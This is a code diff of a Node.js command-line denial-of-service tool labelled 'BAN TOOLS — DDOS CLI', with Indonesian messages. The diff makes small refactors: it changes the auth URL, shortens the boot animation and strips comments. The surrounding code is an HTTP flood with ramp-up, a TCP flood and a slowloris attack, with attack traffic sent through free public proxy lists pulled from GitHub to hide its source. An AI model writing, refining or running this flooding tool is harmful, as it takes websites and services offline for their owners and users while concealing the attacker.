@@ -1,4 +1,6 @@
 // ddos.js — client flood + boot + ramp-up + 5 menit auto-stop + free proxy
+'use strict';
+
 const http = require('http');
 const https = require('https');
 const net = require('net');
@@ -8,7 +10,7 @@ const crypto = require('crypto');
 const A = { r:'\x1b[0m', g:'\x1b[92m', c:'\x1b[96m', y:'\x1b[93m', red:'\x1b[91m', m:'\x1b[95m', dim:'\x1b[2m' };
 const c = (k, t) => `${A[k]}${t}${A.r}`;
 const sleep = ms => new Promise(r => setTimeout(r, ms));
-const AUTH_URL = process.env.AUTH_URL || 'http://localhost:8081';
+const AUTH_URL = process.env.AUTH_URL || 'http://127.0.0.1:8081';
 
 const rl = () => readline.createInterface({ input: process.stdin, output: process.stdout });
 const ask = q => new Promise(r => { const i = rl(); i.question(q, a => { i.close(); r(a.trim()); }); });
@@ -25,17 +27,16 @@ function verifyToken(token) {
   });
 }
 
-// ── boot
 const BOOT_LINES = [
   ['init', 'loading kernel modules'],
   ['net',  'initializing network stack'],
   ['net',  'loading tcp/ip layer'],
-  ['auth', 'connecting to auth server'],
+  ['auth', 'connecting to 127.0.0.1:8081'],
   ['core', 'spawning flood workers'],
   ['core', 'ready'],
 ];
 async function matrixRain(ms) {
-  const cols = process.stdout.columns || 80;
+  const cols = Math.min(process.stdout.columns || 80, 80);
   const rows = Math.min(process.stdout.rows || 24, 20);
   const chars = '01アイウエオカキクケコサシスセソタチツテトナニヌネノ';
   const drops = Array(cols).fill(0).map(() => Math.random() * rows);
@@ -73,7 +74,7 @@ async function loadingBar(label, ms) {
   process.stdout.write(`\r${c('c','  ['+label+'] ')}${c('g','█'.repeat(W))} ${c('g','100% ✔')}\n`);
 }
 async function bootSequence() {
-  await matrixRain(2000);
+  await matrixRain(1800);
   console.log(c('g', '╔══════════════════════════════════════════════╗'));
   console.log(c('g', '║') + c('c', '   B A N   T O O L S   —   D D O S   C L I   ') + c('g', '║'));
   console.log(c('g', '╚══════════════════════════════════════════════╝'));
@@ -82,13 +83,12 @@ async function bootSequence() {
     await sleep(160);
     process.stdout.write(' ' + c('g', '✔') + '\n');
   }
-  await loadingBar('core ', 600);
-  await loadingBar('net  ', 500);
-  await loadingBar('flood', 700);
+  await loadingBar('core ', 500);
+  await loadingBar('net  ', 400);
+  await loadingBar('flood', 600);
   console.log(c('g', '\n  [+] system ready\n'));
 }
 
-// ── target
 function parseTarget(input) {
   let raw = input.trim();
   if (!/^https?:\/\//i.test(raw)) raw = 'http://' + raw;
@@ -99,7 +99,6 @@ const fmt = n => n.toLocaleString('en-US');
 const mkStats = () => ({ sent:0, ok:0, err:0, start:Date.now() });
 const rate = st => { const dt = (Date.now()-st.start)/1000; return dt>0 ? Math.floor(st.sent/dt) : 0; };
 
-// ── proxy loader
 const PROXY_SOURCES = [
   'https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt',
   'https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/http.txt',
@@ -123,7 +122,8 @@ async function loadProxies() {
       for (const line of txt.split('\n')) {
         const s = line.trim();
         if (!s || s.startsWith('#')) continue;
-        try { new URL(s.includes('://') ? s : `http://${s}`); seen.add(s.includes('://') ? s : `http://${s}`); } catch {}
+        const full = s.includes('://') ? s : `http://${s}`;
+        try { new URL(full); seen.add(full); } catch {}
       }
     } catch {}
   }
@@ -131,7 +131,6 @@ async function loadProxies() {
   return PROXY_POOL.length;
 }
 
-// ── HTTP flood ramp-up + 5min auto-stop + proxy
 async function httpFlood(t, durationSec, startConc) {
   const MAX_DUR = 300;
   const dur = Math.min(durationSec, MAX_DUR);
@@ -143,9 +142,7 @@ async function httpFlood(t, durationSec, startConc) {
     'Mozilla/5.0 (Macintosh; Intel Mac OS X 13_0) AppleWebKit/537.36',
   ];
   const nProxy = await loadProxies();
-  console.log(nProxy
-    ? c('y', `  [proxy] ${nProxy} free proxies loaded`)
-    : c('dim', '  [proxy] direct mode (no proxy)'));
+  console.log(nProxy ? c('y', `  [proxy] ${nProxy} free proxies loaded`) : c('dim', '  [proxy] direct mode'));
 
   let concurrency = Math.max(10, startConc);
   const targetRamp = Math.max(50, Math.ceil(startConc * (dur / 60)));
@@ -203,19 +200,17 @@ async function httpFlood(t, durationSec, startConc) {
     );
   }, 400);
 
-  const hardStop = setTimeout(() => console.log(c('y', '\n  [auto-stop] 5 menit — stop')), dur * 1000);
+  setTimeout(() => console.log(c('y', '\n  [auto-stop] 5 menit — stop')), dur * 1000);
 
   await Promise.all(workers);
-  clearInterval(tk); clearInterval(rampTk); clearTimeout(hardStop);
+  clearInterval(tk); clearInterval(rampTk);
   agent.destroy();
   console.log();
   return st;
 }
 
-// ── TCP flood
 async function tcpFlood(t, dur, conc) {
-  const MAX_DUR = 300;
-  const d = Math.min(dur, MAX_DUR);
+  const d = Math.min(dur, 300);
   const end = Date.now() + d * 1000;
   const st = mkStats();
   let active = 0;
@@ -246,10 +241,8 @@ async function tcpFlood(t, dur, conc) {
   return st;
 }
 
-// ── slowloris
 async function slowloris(t, dur, sockets) {
-  const MAX_DUR = 300;
-  const d = Math.min(dur, MAX_DUR);
+  const d = Math.min(dur, 300);
   const st = mkStats();
   const pool = [];
   const openOne = () => new Promise(resolve => {
@@ -283,7 +276,6 @@ async function slowloris(t, dur, sockets) {
   return st;
 }
 
-// ── menu
 async function menu(t) {
   while (true) {
     console.log('');
@@ -314,11 +306,10 @@ async function menu(t) {
   }
 }
 
-// ── main
 (async () => {
   await bootSequence();
   console.log(c('y','  [*] auth server harus jalan: node auth.js'));
-  console.log(c('y','  [*] buka http://localhost:8081 → klik IP → copy token\n'));
+  console.log(c('y',`  [*] buka http://127.0.0.1:8081 → klik IP → copy token\n`));
   const token = await ask(c('g','token 16 digit → '));
   if (!/^\d{16}$/.test(token)) { console.log(c('red','token harus 16 digit')); process.exit(1); }
   console.log(c('dim','verifikasi...'));
